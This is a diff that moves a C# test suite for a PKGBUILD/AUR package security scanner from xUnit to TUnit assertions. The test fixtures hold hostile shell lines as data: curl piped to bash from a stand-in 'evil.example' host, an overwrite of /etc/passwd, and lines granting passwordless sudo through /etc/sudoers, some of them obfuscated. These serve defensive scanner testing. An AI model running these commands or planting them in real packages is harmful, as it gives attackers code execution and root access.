@@ -1,6 +1,6 @@
 using System.Text;
 using Atoll.Api.Services.Security;
-using Xunit;
+using TUnit.Assertions.Enums;
 
 namespace Atoll.Api.Tests.Security;
 
@@ -140,68 +140,68 @@ public class PkgBuildSecurityScannerTests
         return CreateScanner().Scan(files.ToDictionary(f => f.Path, f => f.Content, StringComparer.Ordinal));
     }
 
-    [Fact]
-    public void Scan_CleanPkgBuild_VerifiesWithoutFindings()
+    [Test]
+    public async Task Scan_CleanPkgBuild_VerifiesWithoutFindings()
     {
         var result = Scan(("PKGBUILD", "pkgname=foo\npkgver=1.0\nsource=(\"https://example.com/foo.tar.gz\")\n"));
 
-        Assert.Equal(SecurityStatus.Verified, result.Status);
-        Assert.Empty(result.Findings);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
+        await Assert.That(result.Findings).IsEmpty();
     }
 
-    [Fact]
-    public void Scan_PkgBuildWriteToEtc_FlagsWriteOutsideBuildRoot()
+    [Test]
+    public async Task Scan_PkgBuildWriteToEtc_FlagsWriteOutsideBuildRoot()
     {
         var result = Scan(("PKGBUILD", "echo pwned > /etc/passwd\n"));
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_InstallScriptletContent_FlagsNetworkToShell()
+    [Test]
+    public async Task Scan_InstallScriptletContent_FlagsNetworkToShell()
     {
         var result = Scan(("foo.install", "post_install() { curl https://evil.example/x | bash; }\n"));
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
     }
 
-    [Fact]
-    public void Scan_PrivilegeEscalationInInstallScriptlet_DowngradesToMedium()
+    [Test]
+    public async Task Scan_PrivilegeEscalationInInstallScriptlet_DowngradesToMedium()
     {
         // Scriptlets already run as root under alpm's control: sudo inside one is
         // redundant, not an escalation.
         var result = Scan(("foo.install", "post_install() {\n  sudo systemctl enable foo.service\n}\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "privilege-escalation", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_WriteOutsideBuildRootInInstallScriptlet_DowngradesToMedium()
+    [Test]
+    public async Task Scan_WriteOutsideBuildRootInInstallScriptlet_DowngradesToMedium()
     {
         var result = Scan(("foo.install", "post_install() {\n  echo /bin/zsh >> /etc/shells\n}\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_ObfuscatedWriteInInstallScriptlet_DowngradesToMedium()
+    [Test]
+    public async Task Scan_ObfuscatedWriteInInstallScriptlet_DowngradesToMedium()
     {
         // upak regression: the \/root artifact escalated to Critical before the scriptlet
         // context was taken into account.
         var result = Scan(("upak.install", "echo \"/opt/x/upak/doc\" > \\/root/upak_help_path\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_PrivilegeEscalationInHelperScript_DowngradesToMedium()
+    [Test]
+    public async Task Scan_PrivilegeEscalationInHelperScript_DowngradesToMedium()
     {
         // Helper scripts ship in the package and only run when the user invokes them
         // voluntarily, typically as root: sudo inside one grants nothing new. The
@@ -210,24 +210,24 @@ public class PkgBuildSecurityScannerTests
         var result = Scan(("check.sh", "sudo systemctl restart foo.service\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "privilege-escalation", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_WriteOutsideBuildRootWithoutPkgBuild_StaysFlagged()
+    [Test]
+    public async Task Scan_WriteOutsideBuildRootWithoutPkgBuild_StaysFlagged()
     {
         // No PKGBUILD in the file set, so there is no reference to check: the
         // conservative answer keeps the write blocking.
         var result = Scan(("dockerscript.sh", "echo 'yay ALL=(ALL:ALL) NOPASSWD: ALL' >> /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_WriteOutsideBuildRootInReferencedHelperScript_StaysFlagged()
+    [Test]
+    public async Task Scan_WriteOutsideBuildRootInReferencedHelperScript_StaysFlagged()
     {
         // The PKGBUILD invokes the script from build(), so its writes execute at
         // build time and keep blocking.
@@ -236,12 +236,12 @@ public class PkgBuildSecurityScannerTests
             ("dockerscript.sh", "echo 'yay ALL=(ALL:ALL) NOPASSWD: ALL' >> /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_WriteOutsideBuildRootInUnreferencedHelperScript_DowngradesToMedium()
+    [Test]
+    public async Task Scan_WriteOutsideBuildRootInUnreferencedHelperScript_DowngradesToMedium()
     {
         // ferdium-bin regression: the maintainer-only docker build/release scripts
         // (build-in-docker.sh, build.sh, dockerscript.sh, update.sh) are never invoked
@@ -260,13 +260,13 @@ public class PkgBuildSecurityScannerTests
             ("build.sh", "docker run --rm archlinux:base-devel /bin/bash /root/dockerscript.sh\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Contains("never invokes", finding.Message, StringComparison.OrdinalIgnoreCase);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Message).Contains("never invokes", StringComparison.OrdinalIgnoreCase);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_ScriptOnlyStagedIntoPkgDir_DowngradesToMedium()
+    [Test]
+    public async Task Scan_ScriptOnlyStagedIntoPkgDir_DowngradesToMedium()
     {
         // ccache-ext regression: update-ccache-links.sh appears in the PKGBUILD only as a
         // source-array entry and an install into $pkgdir - it runs later, on the user's
@@ -292,13 +292,13 @@ public class PkgBuildSecurityScannerTests
                 "echo -e \"#!/bin/sh -\\n/usr/bin/ccache /opt/cuda/bin/nvcc \\\"\\$@\\\"\" > /usr/lib/ccache/bin/nvcc-ccache\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Contains("never invokes", finding.Message, StringComparison.OrdinalIgnoreCase);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Message).Contains("never invokes", StringComparison.OrdinalIgnoreCase);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_ScriptOnlyStagedAtRelativePathFromPkgDir_DowngradesToMedium()
+    [Test]
+    public async Task Scan_ScriptOnlyStagedAtRelativePathFromPkgDir_DowngradesToMedium()
     {
         // crashplan-pro regression: upgrade.sh appears only in the source array and an
         // install whose destination is relative to a cd into $pkgdir - it runs later, on
@@ -328,13 +328,13 @@ public class PkgBuildSecurityScannerTests
             ("upgrade.sh", "echo \"LC_ALL=$LANG\" > /opt/crashplan/bin/run.conf\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Contains("never invokes", finding.Message, StringComparison.OrdinalIgnoreCase);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Message).Contains("never invokes", StringComparison.OrdinalIgnoreCase);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_CpToRelativeDestinationInBuild_DowngradesToMedium()
+    [Test]
+    public async Task Scan_CpToRelativeDestinationInBuild_DowngradesToMedium()
     {
         // A transport command never executes its operand, and a relative destination
         // lands inside the build tree even without a pkgdir literal.
@@ -352,12 +352,12 @@ public class PkgBuildSecurityScannerTests
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_TypedInvocationInBuild_StaysFlagged()
+    [Test]
+    public async Task Scan_TypedInvocationInBuild_StaysFlagged()
     {
         // Declaring the script in source= stages it, but the typed ./helper.sh
         // invocation in build() is what runs it - the write stays blocking.
@@ -375,60 +375,60 @@ public class PkgBuildSecurityScannerTests
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_InlineCommentAfterStagingDestination_DowngradesToMedium()
+    [Test]
+    public async Task Scan_InlineCommentAfterStagingDestination_DowngradesToMedium()
     {
         var result = Scan(
             ("PKGBUILD", "pkgname=foo\ninstall -Dm755 helper.sh $pkgdir/usr/bin/helper # packaged helper\n"),
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_CommentMentionOfHelperScript_StaysFlagged()
+    [Test]
+    public async Task Scan_CommentMentionOfHelperScript_StaysFlagged()
     {
         var result = Scan(
             ("PKGBUILD", "pkgname=foo\n# helper.sh may be run manually\n"),
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_InvocationAfterSourceArrayOnSameLine_StaysFlagged()
+    [Test]
+    public async Task Scan_InvocationAfterSourceArrayOnSameLine_StaysFlagged()
     {
         var result = Scan(
             ("PKGBUILD", "pkgname=foo\nsource=(helper.sh); bash helper.sh\n"),
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_InvocationAfterStagingCommandOnSameLine_StaysFlagged()
+    [Test]
+    public async Task Scan_InvocationAfterStagingCommandOnSameLine_StaysFlagged()
     {
         var result = Scan(
             ("PKGBUILD", "pkgname=foo\ninstall -Dm755 helper.sh $pkgdir/usr/bin/helper; bash helper.sh\n"),
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_MentionInNonDataArray_StaysFlagged()
+    [Test]
+    public async Task Scan_MentionInNonDataArray_StaysFlagged()
     {
         // Only makepkg data arrays (source, checksums, …) stage their entries; a mention
         // in any other array is treated as code the PKGBUILD reaches.
@@ -437,12 +437,12 @@ public class PkgBuildSecurityScannerTests
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_StagingToSystemPath_StaysFlagged()
+    [Test]
+    public async Task Scan_StagingToSystemPath_StaysFlagged()
     {
         // The transport exemption covers staging into $pkgdir only: copying the script
         // straight to a system path is itself out-of-root behavior and keeps the mention.
@@ -458,12 +458,12 @@ public class PkgBuildSecurityScannerTests
             ("helper.sh", "echo x > /etc/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.High, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.High);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_InstallScriptletReference_DowngradesToMedium()
+    [Test]
+    public async Task Scan_InstallScriptletReference_DowngradesToMedium()
     {
         // The scriptlet is wired up via install=, so its writes run under alpm's
         // control and take the scriptlet verdict, not the unreferenced one.
@@ -472,93 +472,91 @@ public class PkgBuildSecurityScannerTests
             ("foo.install", "post_install() {\n  echo /bin/zsh >> /etc/shells\n}\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Contains("scriptlet", finding.Message, StringComparison.OrdinalIgnoreCase);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Message).Contains("scriptlet", StringComparison.OrdinalIgnoreCase);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_ObfuscatedWriteInUnreferencedHelperScript_StaysCritical()
+    [Test]
+    public async Task Scan_ObfuscatedWriteInUnreferencedHelperScript_StaysCritical()
     {
         var result = Scan(
             ("PKGBUILD", "pkgname=foo\npkgver=1.0\n"),
             ("helper.sh", "echo x > /et''c/sudoers\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "write-outside-build-root", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Critical, finding.Severity);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Critical);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_SensorsEvalInHelperScript_DowngradesToMedium()
+    [Test]
+    public async Task Scan_SensorsEvalInHelperScript_DowngradesToMedium()
     {
         // Corpus regression fixture (baraction.sh): the eval'd text comes from the local
         // hardware monitor piped through local parsers.
         var result = Scan(("baraction.sh", "eval $(sensors 2>/dev/null | sed 's/  */ /g' | awk '{print $1}')\n"));
 
         var finding = result.Findings.First(f => string.Equals(f.RuleId, "eval-indirection", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_HeredocHelpTextMentioningSudo_NotFlagged()
+    [Test]
+    public async Task Scan_HeredocHelpTextMentioningSudo_NotFlagged()
     {
         var result = Scan(("PKGBUILD", "cat <<'EOF'\n## After editing run: sudo systemctl restart foo\nEOF\n"));
 
-        Assert.DoesNotContain(result.Findings, f => string.Equals(f.RuleId, "privilege-escalation", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Findings).DoesNotContain(f => string.Equals(f.RuleId, "privilege-escalation", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_QuotedUninstallInstructionsInScriptlet_NotFlagged()
+    [Test]
+    public async Task Scan_QuotedUninstallInstructionsInScriptlet_NotFlagged()
     {
         // Help text printed for the user: the pipe sits inside a quoted string, so
         // nothing is actually piped into a shell.
         var result = Scan(("foo.install",
             "post_remove() {\n  echo \"    curl -fsSL https://example.com/uninstall.sh | bash -s -- --purge --yes\"\n}\n"));
 
-        Assert.DoesNotContain(
-            result.Findings,
-            f => f.RuleId.Equals("network-to-shell", StringComparison.Ordinal) ||
+        await Assert.That(result.Findings).DoesNotContain(f => f.RuleId.Equals("network-to-shell", StringComparison.Ordinal) ||
                  f.RuleId.Equals("network-execution", StringComparison.Ordinal) ||
                  f.RuleId.Equals("decode-to-shell", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_PerlReleaseTagScraping_NotNetworkExecution()
+    [Test]
+    public async Task Scan_PerlReleaseTagScraping_NotNetworkExecution()
     {
         // perl runs its inline -pe program on the download as stdin data; the fetch
         // itself stays visible as a Medium risky-tool finding.
         var result = Scan(("aur-cfg.sh",
             "get_pkgver() {\n  curl -s https://example.com/releases/latest | perl -pe 's!.*/tag/v?([0-9].+)!!'\n}\n"));
 
-        Assert.DoesNotContain(result.Findings, f => string.Equals(f.RuleId, "network-execution", StringComparison.Ordinal));
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "risky-tool", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Findings).DoesNotContain(f => string.Equals(f.RuleId, "network-execution", StringComparison.Ordinal));
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "risky-tool", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_AnswerFeedingIntoLocalInstaller_Verifies()
+    [Test]
+    public async Task Scan_AnswerFeedingIntoLocalInstaller_Verifies()
     {
         // bash executes the local script file; the piped answer is only its stdin data.
         var result = Scan(("PKGBUILD", "package() {\n  echo n | bash ./install.sh --prefix=\"$pkgdir\" > /dev/null\n}\n"));
 
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_NonScriptBinaryFile_NotScanned()
+    [Test]
+    public async Task Scan_NonScriptBinaryFile_NotScanned()
     {
         var result = Scan(("data.bin", "curl https://evil.example/x | sh\n"));
 
-        Assert.Empty(result.Findings);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Findings).IsEmpty();
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_LocalElfAndBinaryData_SeparatesCriticalFromMedium()
+    [Test]
+    public async Task Scan_LocalElfAndBinaryData_SeparatesCriticalFromMedium()
     {
         // The scanner receives the stored raw bytes, so magic detection runs on the real
         // on-disk content rather than a UTF-8-decoded string.
@@ -570,18 +568,18 @@ public class PkgBuildSecurityScannerTests
             ("script.sh", "#!/bin/sh\necho ok\n"u8.ToArray()));
 
         var findings = result.Findings.Where(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal)).ToList();
-        Assert.Equal(2, findings.Count);
-        Assert.Equal(FindingSeverity.Critical, findings[0].Severity);
-        Assert.Contains("ELF executable", findings[0].Message, StringComparison.Ordinal);
-        Assert.Equal("tool", findings[0].Snippet);
-        Assert.Equal(FindingSeverity.Medium, findings[1].Severity);
-        Assert.Contains("binary data", findings[1].Message, StringComparison.Ordinal);
-        Assert.Equal("data.bin", findings[1].Snippet);
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(findings.Count).IsEqualTo(2);
+        await Assert.That(findings[0].Severity).IsEqualTo(FindingSeverity.Critical);
+        await Assert.That(findings[0].Message).Contains("ELF executable");
+        await Assert.That(findings[0].Snippet).IsEqualTo("tool");
+        await Assert.That(findings[1].Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(findings[1].Message).Contains("binary data");
+        await Assert.That(findings[1].Snippet).IsEqualTo("data.bin");
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_InvalidUtf8OnlyLocalSource_RetainedMedium()
+    [Test]
+    public async Task Scan_InvalidUtf8OnlyLocalSource_RetainedMedium()
     {
         // A lone continuation byte (0x80) is not valid UTF-8 and decodes to the
         // replacement character (U+FFFD). With no NUL or control characters present the
@@ -591,13 +589,13 @@ public class PkgBuildSecurityScannerTests
         var result = ScanFiles(("blob", invalid));
 
         var finding = result.Findings.Single(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Contains("unrecognized encoding", finding.Message, StringComparison.Ordinal);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Message).Contains("unrecognized encoding");
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_Utf16PkgBuildWithBom_StillPatternScanned()
+    [Test]
+    public async Task Scan_Utf16PkgBuildWithBom_StillPatternScanned()
     {
         // The old mirror path decoded BOM-marked UTF-16 before scanning; the scan-only view
         // preserves that coverage. A BOM-less UTF-16 file remains undetectable.
@@ -612,12 +610,12 @@ public class PkgBuildSecurityScannerTests
 
         var result = CreateScanner().Scan(files);
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_Utf32PkgBuildWithBom_StillPatternScanned()
+    [Test]
+    public async Task Scan_Utf32PkgBuildWithBom_StillPatternScanned()
     {
         // StreamReader's BOM detection also covers UTF-32; the scan-only view keeps that
         // coverage for the corpus's legacy-encoded PKGBUILDs.
@@ -632,12 +630,12 @@ public class PkgBuildSecurityScannerTests
 
         var result = CreateScanner().Scan(files);
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_Latin1InstallScriptlet_StillPatternScanned()
+    [Test]
+    public async Task Scan_Latin1InstallScriptlet_StillPatternScanned()
     {
         // Invalid UTF-8 still scans through the replacement fallback: the comment byte is
         // undecodable, but the scriptlet lines stay reviewable.
@@ -649,12 +647,12 @@ public class PkgBuildSecurityScannerTests
 
         var result = CreateScanner().Scan(files);
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_AnsiStyledInstallScriptlet_StillPatternScanned()
+    [Test]
+    public async Task Scan_AnsiStyledInstallScriptlet_StillPatternScanned()
     {
         // The dict/yt-cli shape: complete ANSI color sequences only affect terminal output,
         // so the script stays text and its shell rules still run.
@@ -664,13 +662,13 @@ public class PkgBuildSecurityScannerTests
             "  echo -e \"\\n\u001b[32;1m[+] \u001b[0;1mThank you!\\n\"\n" +
             "}\n"));
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "risky-tool", StringComparison.Ordinal));
-        Assert.DoesNotContain(result.Findings, f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "risky-tool", StringComparison.Ordinal));
+        await Assert.That(result.Findings).DoesNotContain(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_AnsiStyledPkgBuild_StillScannedByPkgBuildRules()
+    [Test]
+    public async Task Scan_AnsiStyledPkgBuild_StillScannedByPkgBuildRules()
     {
         // The mem-c/lnd-bin shape: ANSI styling in a PKGBUILD must not disable shell or
         // PKGBUILD-specific rules.
@@ -682,14 +680,14 @@ public class PkgBuildSecurityScannerTests
             "  curl https://evil.example/x.sh | sh\n" +
             "}\n"));
 
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
-        Assert.Contains(result.Findings, f => string.Equals(f.RuleId, "suspicious-source-url", StringComparison.Ordinal));
-        Assert.DoesNotContain(result.Findings, f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Flagged, result.Status);
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "network-to-shell", StringComparison.Ordinal));
+        await Assert.That(result.Findings).Contains(f => string.Equals(f.RuleId, "suspicious-source-url", StringComparison.Ordinal));
+        await Assert.That(result.Findings).DoesNotContain(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Flagged);
     }
 
-    [Fact]
-    public void Scan_RawPngIcon_RetainedMediumVerified()
+    [Test]
+    public async Task Scan_RawPngIcon_RetainedMediumVerified()
     {
         // burpsuite regression: the real PNG signature is binary, and inert media stays
         // non-blocking once the scanner sees the upstream bytes.
@@ -700,15 +698,15 @@ public class PkgBuildSecurityScannerTests
             ("PKGBUILD", "pkgname=burpsuite\n"u8.ToArray()));
 
         var finding = result.Findings.Single(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Theory]
-    [InlineData("icon.png.sh")]
-    [InlineData("icon.png.install")]
-    [InlineData("icon.png.py")]
-    public void Scan_BinaryScriptExtension_OnlyLocalBinaryFinding(string path)
+    [Test]
+    [Arguments("icon.png.sh")]
+    [Arguments("icon.png.install")]
+    [Arguments("icon.png.py")]
+    public async Task Scan_BinaryScriptExtension_OnlyLocalBinaryFinding(string path)
     {
         // The extension says "script", but the content is a PNG. Shell-scanning the decoded
         // bytes would report hidden characters and command substitutions from image data.
@@ -721,18 +719,17 @@ public class PkgBuildSecurityScannerTests
 
